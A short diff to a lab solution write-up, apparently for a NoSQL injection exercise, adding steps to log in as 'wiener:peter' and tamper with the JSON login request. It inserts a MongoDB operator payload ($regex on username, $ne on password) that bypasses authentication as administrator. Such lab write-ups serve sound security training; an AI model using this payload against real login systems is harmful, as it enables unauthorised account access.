@@ -21,6 +21,17 @@
 
 - Solution
 
-    1. Get familiar with [MongoDB](https://www.mongodb.com/docs/manual/reference/operator/query/).
+    1. Log in as `wiener:peter`. Observe the JSON POST request.
+    2. Tamper with it, to login as `administrator`. Get familiar with [MongoDB](https://www.mongodb.com/docs/manual/reference/operator/query/).
+        ```json
+        {
+            "username": {
+                "$regex":"admin.*"
+            },
+            "password": {
+                "$ne": ""
+            }
+        }
+        ```
 
 </details>
